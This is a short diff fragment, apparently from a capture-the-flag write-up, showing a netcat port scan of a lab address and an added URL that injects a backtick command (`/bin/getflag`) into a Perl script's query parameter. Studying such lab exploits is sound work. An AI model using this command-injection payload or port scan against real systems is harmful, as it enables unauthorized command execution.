@@ -5,6 +5,9 @@ nc -z -v 192.168.178.56 1-10000 2>&1 | grep "succeeded"
 ```
 
 `4646 4747 4242 80`
+
+http://192.168.178.56:4747/level04.pl?x="\`/bin/getflag\`"
+
 ***
 
 # Appendix
